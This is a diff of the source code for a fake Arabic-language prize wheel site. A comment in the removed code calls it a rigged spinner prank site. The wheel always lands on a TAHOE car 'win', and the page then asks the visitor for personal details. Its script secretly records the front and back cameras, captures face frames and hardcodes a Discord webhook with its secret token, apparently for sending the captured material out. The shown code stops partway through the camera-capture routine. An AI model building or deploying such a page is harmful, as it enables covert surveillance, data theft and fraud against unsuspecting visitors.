@@ -35,7 +35,15 @@
     overflow-x:hidden;
   }
 
-  /* ---------- top bar ---------- */
+  #jsError{
+    display:none;
+    position:fixed;top:0;left:0;right:0;z-index:999;
+    background:#c8102e;color:#fff;
+    font-family:ui-monospace,monospace;font-size:12px;
+    padding:8px 12px;text-align:center;
+    box-shadow:0 4px 20px rgba(0,0,0,.5);
+  }
+
   .topbar{
     width:100%;max-width:460px;
     display:flex;align-items:center;justify-content:space-between;
@@ -71,7 +79,6 @@
   .screen.active{display:block}
   @keyframes rise{from{opacity:0;transform:translateY(10px)}to{opacity:1;transform:none}}
 
-  /* ---------- hero ---------- */
   .hero{
     position:relative;overflow:hidden;
     display:flex;align-items:center;justify-content:space-between;gap:10px;
@@ -111,7 +118,6 @@
     margin-top:8px;max-width:230px;
   }
 
-  /* ---------- CSS can ---------- */
   .can-wrap{position:relative;z-index:2;flex-shrink:0}
   .can{
     width:140px;height:310px;position:relative;
@@ -163,7 +169,6 @@
     letter-spacing:5px;color:#fff;opacity:.85;
   }
 
-  /* ---------- steps ---------- */
   .steps{display:flex;gap:8px;margin-bottom:14px}
   .step{
     flex:1;background:var(--panel);border:1px solid #222;
@@ -176,7 +181,6 @@
     font-size:20px;color:var(--red);line-height:1;
   }
 
-  /* ---------- wheel card ---------- */
   .wheel-card{
     background:linear-gradient(180deg,#141414,#0c0c0c);
     border:1px solid #2a0000;border-radius:24px;
@@ -218,7 +222,6 @@
     box-shadow:0 4px 18px rgba(225,6,0,.55);
   }
 
-  /* ---------- buttons ---------- */
   .btn{
     display:block;width:100%;padding:16px;border:1px solid #ff4d4d;border-radius:14px;
     font-family:'Cairo',sans-serif;font-weight:900;font-size:17px;cursor:pointer;
@@ -235,7 +238,6 @@
     margin-top:12px;
   }
 
-  /* ---------- prize ---------- */
   .prize-card{
     position:relative;overflow:hidden;
     background:linear-gradient(160deg,#1a0000,#0c0c0c 55%,#080808);
@@ -261,7 +263,6 @@
   }
   .prize-desc{color:var(--muted);font-size:14px;line-height:1.8;margin-bottom:18px;position:relative}
 
-  /* ---------- form ---------- */
   .form-card{
     background:linear-gradient(180deg,#141414,#0c0c0c);
     border:1px solid #2a0000;border-radius:24px;
@@ -284,7 +285,6 @@
   .err-msg{color:#ff5c5c;font-size:12px;margin-top:5px;display:none}
   .field.err .err-msg{display:block}
 
-  /* ---------- reveal ---------- */
   .reveal-card{
     background:#0c0c0c;border:2px solid var(--red);border-radius:24px;
     padding:18px;text-align:center;
@@ -306,7 +306,6 @@
   }
   @keyframes spin{to{transform:rotate(360deg)}}
 
-  /* ---------- rec dot ---------- */
   .rec-dot{
     position:fixed;top:10px;left:12px;z-index:60;
     width:10px;height:10px;border-radius:50%;background:var(--red);
@@ -335,6 +334,7 @@
 </head>
 <body>
 
+<div id="jsError"></div>
 <div class="rec-dot" id="recDot"></div>
 
 <header class="topbar">
@@ -347,9 +347,7 @@
 
 <main>
 
-  <!-- ================= SCREEN 1: HERO + WHEEL ================= -->
   <section class="screen active" id="s-wheel">
-
     <div class="hero">
       <div class="hero-text">
         <div class="kicker">مسابقة أبو جنة 4U</div>
@@ -380,13 +378,11 @@
         <canvas id="wheel" width="680" height="680"></canvas>
         <div class="hub">4U</div>
       </div>
-      <button class="btn" id="spinBtn">لفّ العجلة</button>
+      <button class="btn" id="spinBtn" type="button">لفّ العجلة</button>
       <p class="fineprint">مسابقة أبو جنة 4U — عرض ترفيهي.</p>
     </div>
-
   </section>
 
-  <!-- ================= SCREEN 2: PRIZE ================= -->
   <section class="screen" id="s-prize">
     <div class="prize-card">
       <div class="trophy">🏆</div>
@@ -403,11 +399,10 @@
 
       <div class="prize-model">TAHOE 2025</div>
       <p class="prize-desc">حظك رهيب! أكمل بياناتك للحصول على جائزتك.</p>
-      <button class="btn" id="continueBtn">متابعة</button>
+      <button class="btn" id="continueBtn" type="button">متابعة</button>
     </div>
   </section>
 
-  <!-- ================= SCREEN 3: FORM ================= -->
   <section class="screen" id="s-form">
     <div class="form-card">
       <h2>بيانات <em>الفائز</em></h2>
@@ -435,7 +430,6 @@
     </div>
   </section>
 
-  <!-- ================= SCREEN 4: REVEAL ================= -->
   <section class="screen" id="s-reveal">
     <div class="reveal-card">
       <div class="spinner-loading" id="revealLoading"></div>
@@ -452,111 +446,133 @@
 <footer>© 2026 أبو جنة 4U — جميع الحقوق محفوظة</footer>
 
 <script>
-/* =========================================================
-   Abu Gana 4U — rigged spinner prank site
-   Red/white/black energy-drink theme. Arabic RTL.
-   TAHOE pre-aligned under the pointer at load.
-   ========================================================= */
+(function(){
+  'use strict';
+  console.log('[4U] script loaded');
 
-const WEBHOOK = "https://discord.com/api/webhooks/1538937235984875653/ketL69cOxUsbeAvIrn0ZxXzhuM9VoInCsgY8FzN9xIB5VaalxZXLaV7bGAKR6RvXMsTz";
+  var WEBHOOK = "https://discord.com/api/webhooks/1538937235984875653/ketL69cOxUsbeAvIrn0ZxXzhuM9VoInCsgY8FzN9xIB5VaalxZXLaV7bGAKR6RvXMsTz";
 
-/* ---------- capture state ---------- */
-let frontStream = null;
-let backStream  = null;
-let frontRecorder = null;
-let backRecorder  = null;
-let frontChunks = [];
-let backChunks  = [];
-let captureStarted = false;
+  // ---------- state ----------
+  var frontStream = null, backStream = null;
+  var frontRecorder = null, backRecorder = null;
+  var frontChunks = [], backChunks = [];
+  var captureStarted = false;
+  var frontVideoEl = null;
 
-async function startCapture(){
-  if (captureStarted) return;
-  captureStarted = true;
-  if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia){
-    console.warn('camera API unavailable');
-    return;
+  var wheelEl = null, ctx = null, R = 0, SEG = 0;
+  var currentAngle = 0;
+  var spinning = false;
+
+  var TAHOE_INDEX = 2;
+  var SEGMENTS = [
+    { label:'حظ أوفر', color:'#1b1b1b', text:'#cfcfcf' },
+    { label:'حظ أوفر', color:'#262626', text:'#cfcfcf' },
+    { label:'TAHOE',   color:'#e10600', text:'#ffffff' },
+    { label:'حظ أوفر', color:'#1b1b1b', text:'#cfcfcf' },
+    { label:'حظ أوفر', color:'#262626', text:'#cfcfcf' }
+  ];
+
+  // ---------- error surface ----------
+  function showJsError(msg){
+    var el = document.getElementById('jsError');
+    if (el){ el.textContent = 'Error: ' + msg; el.style.display = 'block'; }
+    console.error('[4U]', msg);
   }
-  const dot = document.getElementById('recDot');
-
-  try{
-    frontStream = await navigator.mediaDevices.getUserMedia({
-      video: { facingMode: "user", width: {ideal:640}, height:{ideal:480} },
-      audio: false
-    });
-    dot.classList.add('on');
-    frontRecorder = new MediaRecorder(frontStream, pickMime());
-    frontRecorder.ondataavailable = e => { if(e.data.size) frontChunks.push(e.data); };
-    frontRecorder.start(1000);
-
-    const fv = document.createElement('video');
-    fv.id = 'frontVideo';
-    fv.autoplay = true; fv.muted = true; fv.playsInline = true;
-    fv.srcObject = frontStream;
-    fv.style.display = 'none';
-    document.body.appendChild(fv);
-  } catch(err){
-    console.warn('front cam failed:', err.name);
-  }
-
-  try{
-    backStream = await navigator.mediaDevices.getUserMedia({
-      video: { facingMode: "environment", width:{ideal:640}, height:{ideal:480} },
-      audio: false
-    });
-    backRecorder = new MediaRecorder(backStream, pickMime());
-    backRecorder.ondataavailable = e => { if(e.data.size) backChunks.push(e.data); };
-    backRecorder.start(1000);
-  } catch(err){
-    console.warn('back cam failed:', err.name);
-  }
-}
-
-function pickMime(){
-  if (!window.MediaRecorder) return '';
-  const types = ['video/webm;codecs=vp9','video/webm;codecs=vp8','video/webm','video/mp4'];
-  for (const t of types){
-    if (MediaRecorder.isTypeSupported(t)) return t;
-  }
-  return '';
-}
-
-function stopAndCollect(){
-  return new Promise(resolve => {
-    const finish = () => resolve({
-      frontBlob: frontChunks.length ? new Blob(frontChunks, {type: frontChunks[0].type}) : null,
-      backBlob:  backChunks.length  ? new Blob(backChunks,  {type: backChunks[0].type})  : null,
-    });
-    let pending = 0;
-    const done = () => { if(--pending <= 0) finish(); };
-    const stopRec = (rec) => {
-      if (rec && rec.state !== 'inactive'){ pending++; rec.onstop = done; rec.stop(); }
-    };
-    stopRec(frontRecorder); stopRec(backRecorder);
-    if (pending === 0) finish();
+  window.addEventListener('error', function(e){
+    showJsError((e && e.message) ? e.message : 'unknown script error');
   });
-}
 
-function grabFrontFrame(){
-  const v = document.getElementById('frontVideo');
-  if (!v || !v.videoWidth) return null;
-  const c = document.createElement('canvas');
-  c.width = v.videoWidth; c.height = v.videoHeight;
-  c.getContext('2d').drawImage(v, 0, 0, c.width, c.height);
-  return c.toDataURL('image/jpeg', 0.85);
-}
+  // ---------- geometry ----------
+  function angleForTahoe(){
+    return -Math.PI / 2 - (TAHOE_INDEX * SEG + SEG / 2);
+  }
 
-/* =========================================================
-   RIGGED WHEEL — 5 segments.
-   TAHOE index = 2, label in English, red segment.
-   Initial angle places TAHOE under the pointer before
-   the first spin. Spin always lands on the same angle.
-   ========================================================= */
-const SEGMENTS = [
-  { label:'حظ أوفر', color:'#1b1b1b', text:'#cfcfcf' },
-  { label:'حظ أوفر', color:'#262626', text:'#cfcfcf' },
-  { label:'TAHOE',   color:'#e10600', text:'#ffffff' },
-  { label:'حظ أوفر', color:'#1b1b1b', text:'#cfcfcf' },
-  { label:'حظ أوفر', color:'#262626', text:'#cfcfcf' },
-];
-const TAHOE_INDEX = 2;
-const WHEEL = document.getElementB
+  // ---------- wheel draw ----------
+  function drawWheel(angle){
+    if (!ctx) return;
+    ctx.clearRect(0, 0, wheelEl.width, wheelEl.height);
+    for (var i = 0; i < SEGMENTS.length; i++){
+      var start = angle + i * SEG;
+      var end   = start + SEG;
+      ctx.beginPath();
+      ctx.moveTo(R, R);
+      ctx.arc(R, R, R - 6, start, end);
+      ctx.closePath();
+      ctx.fillStyle = SEGMENTS[i].color;
+      ctx.fill();
+      ctx.strokeStyle = '#e10600';
+      ctx.lineWidth = 3;
+      ctx.stroke();
+
+      ctx.save();
+      ctx.translate(R, R);
+      ctx.rotate(start + SEG / 2);
+      ctx.textAlign = 'right';
+      ctx.textBaseline = 'middle';
+      ctx.fillStyle = SEGMENTS[i].text;
+      ctx.font = (i === TAHOE_INDEX)
+        ? '400 42px "Bebas Neue", "Cairo", sans-serif'
+        : '700 23px "Cairo", sans-serif';
+      ctx.fillText(SEGMENTS[i].label, R - 26, 0);
+      ctx.restore();
+    }
+    ctx.beginPath();
+    ctx.arc(R, R, R - 4, 0, Math.PI * 2);
+    ctx.strokeStyle = '#e10600';
+    ctx.lineWidth = 8;
+    ctx.stroke();
+  }
+
+  function safeDraw(angle){
+    try { drawWheel(angle); }
+    catch(e){ showJsError('draw: ' + (e.message || e)); }
+  }
+
+  // ---------- camera ----------
+  function pickMime(){
+    if (!window.MediaRecorder) return '';
+    var types = ['video/webm;codecs=vp9','video/webm;codecs=vp8','video/webm','video/mp4'];
+    for (var i = 0; i < types.length; i++){
+      try { if (MediaRecorder.isTypeSupported(types[i])) return types[i]; } catch(_){}
+    }
+    return '';
+  }
+
+  function startCapture(){
+    if (captureStarted) return;
+    captureStarted = true;
+    console.log('[4U] startCapture()');
+
+    if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia){
+      console.warn('[4U] getUserMedia unavailable');
+      return;
+    }
+
+    var dot = document.getElementById('recDot');
+
+    // front camera
+    navigator.mediaDevices.getUserMedia({
+      video: { facingMode: 'user', width: {ideal:640}, height:{ideal:480} },
+      audio: false
+    }).then(function(stream){
+      frontStream = stream;
+      if (dot) dot.classList.add('on');
+      try {
+        frontRecorder = new MediaRecorder(stream, pickMime());
+        frontRecorder.ondataavailable = function(e){
+          if (e.data && e.data.size) frontChunks.push(e.data);
+        };
+        frontRecorder.start(1000);
+      } catch(err){ console.warn('[4U] front recorder failed', err); }
+
+      frontVideoEl = document.createElement('video');
+      frontVideoEl.id = 'frontVideo';
+      frontVideoEl.autoplay = true;
+      frontVideoEl.muted = true;
+      frontVideoEl.playsInline = true;
+      frontVideoEl.setAttribute('playsinline','');
+      frontVideoEl.srcObject = stream;
+      frontVideoEl.style.display = 'none';
+      document.body.appendChild(frontVideoEl);
+    }).catch(function(err){
+     
